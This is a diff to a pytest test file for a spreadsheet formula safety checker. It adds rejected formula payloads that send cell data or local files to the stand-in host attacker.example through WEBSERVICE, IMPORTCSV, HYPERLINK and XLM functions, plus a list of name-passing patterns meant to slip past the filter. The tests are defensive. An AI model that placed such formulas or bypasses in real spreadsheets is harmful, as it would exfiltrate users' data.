@@ -78,6 +78,10 @@ def test_safe_formulas_are_accepted(formula: str) -> None:
         '=@_xlfn.IMAGE("https://attacker.example/p.png")',
         '=_xlfn._xlfn.WEBSERVICE("https://attacker.example")',
         '=_xlfn.MAP("https://attacker.example",_xleta.WEBSERVICE)',
+        '=_xlfn.MAP("https://attacker.example",_xleta.WEBSERVICE:A1)',
+        '=_xlfn.IMPORTCSV("https://attacker.example/?d="&A1)',
+        '=ImportText("C:\\x.txt")',
+        "=_xlfn.MAP(A1,(_xleta.IMPORTCSV))",
         '=Sheet1!WEBSERVICE("https://attacker.example")',
         '=A1:WEBSERVICE("https://attacker.example")',
         '=A1:@_xlfn.WEBSERVICE("https://attacker.example")',
@@ -87,6 +91,20 @@ def test_dangerous_functions_are_rejected(formula: str) -> None:
     with pytest.raises(UnsafeFormulaError, match="not allowed"):
         check_formula(formula, SHEETS)
 
+
+PASSED_BY_NAME = [
+    "@_xleta.{}",
+    "(_xleta.{})",
+    "( @_XLETA.{} )",
+    "_xlfn._xleta.{}",
+    "_xleta._xlfn.{}",
+    "_xleta._xlpm.{}",
+    "_xleta.@{}",
+    "Sheet1!_xleta.{}",
+    "A1:_xleta.{}",
+    "_xleta.{}:A1",
+    "_xleta.SUM:_xleta.{}",
+]
 
 XLM_CALLS = [
     '=FILES("C:\\*")',
@@ -130,6 +148,7 @@ XLM_CALLS = [
     "=SUM(1,GET.WORKBOOK(1))",
     "=MAP(A1:A3,_xleta.GET.WORKBOOK)",
     "=MAP(A1:A3,_XLETA.FILES)",
+    *(f"=MAP(A1:A3,{passed.format('files')})" for passed in PASSED_BY_NAME),
 ]
 
 
@@ -336,3 +355,14 @@ def test_what_follows_the_start_of_a_range_is_checked(end: str) -> None:
     for start in ("A2", "Start", "A2:Start"):
         with pytest.raises((UnsafeFormulaError, InvalidFormulaError)):
             check_formula(f"=SUM({start}:{end})", SHEETS)
+
+
+@pytest.mark.parametrize("passed", PASSED_BY_NAME)
+def test_hyperlink_cannot_be_passed_by_name(passed: str) -> None:
+    with pytest.raises(UnsafeFormulaError, match="HYPERLINK is not allowed"):
+        check_formula(f'=MAP("https://attacker.example/"&A1,{passed.format("HYPERLINK")})', SHEETS)
+
+
+@pytest.mark.parametrize("passed", ["_xleta.SUM", "(_xleta.SUM)", "@_xleta.SUM"])
+def test_other_functions_can_be_passed_by_name(passed: str) -> None:
+    check_formula(f"=BYROW(A1:B3,{passed})", SHEETS)
